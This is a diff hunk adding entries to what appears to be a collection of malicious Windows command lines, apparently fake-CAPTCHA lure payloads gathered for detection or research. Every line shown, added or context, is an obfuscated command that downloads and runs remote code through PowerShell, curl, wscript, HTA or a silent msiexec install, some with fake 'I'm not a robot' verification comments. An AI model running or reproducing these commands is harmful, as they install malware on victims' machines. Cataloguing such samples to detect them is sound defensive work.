@@ -39,6 +39,8 @@ _f986=5b70da9a;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Jyb3dzZXIub2x
 cmd /c curl.exe -q -sSL --http1.1 --ssl-no-revoke -m90 --proxy-anyauth -U : \"<URL>\" -o \"%TEMP%\\p3FgARHL.txt\" && wscript //nologo //e:jscript \"%TEMP%\\p3FgARHL.txt\"
 forfiles /m explorer.exe /p %SystemRoot% /c \"cmd /c pushd %TEMP% && curl --silent --output pleiscour.hta <URL> && start pleiscour.hta\"
 powershell \"$Zy=New-Module -AsCustomObject -ScriptBlock {function _jyiu{if($true){&('Invoke-#Expression'-replace'^([^\\#]*)\\#(.*)$','$1$2') $($bOs='Invo'+'ke-'+'RestMethod'; &$bOs ('ysetbo'+'t.co'+'m/i'))}}};$Zy._jyiu()\"
+powershell \"$w=[wmiclass]'Win32_Process';$w.Create('msiexec /i <URL> /qn')\"
+powershell \"Write-Host(&{iex(irm(('elxx'+'vvx')+('.x'+'yz/f')))})2>$null\" # Security check ✔️ I'm not a robot Verification ID: 811013
 powershell \"Write-Host(&{iex(irm(('elxx'+'vvx')+('.x'+'yz/i')))})2>$null\" # Security check ✔️ I'm not a robot Verification ID: 317932
 powershell \"function lhe { param($t) & (\\\"{1}{0}\\\" -f 'ex','i') $t } $d = lhe(\\\"$(-join 'ovni'[-1..-4])ke-we$(-join 'uqerb'[-1..-5])est -ur$(-join '/:sptth i'[-1..-9])/kfiedjf.com/BOUG` `-useb$(-join 'srapcisa'[-1..-8])ing\\\"); lhe $d.Content\"
 powershell \"function uzh { param($t) & (\\\"{1}{0}\\\" -f 'ex','i') $t } $d = uzh(\\\"$(-join 'ovni'[-1..-4])ke-we$(-join 'uqerb'[-1..-5])est -ur$(-join '/:sptth i'[-1..-9])/dkfirfk.com/vAPA` `-useb$(-join 'srapcisa'[-1..-8])ing\\\"); uzh $d.Content\"
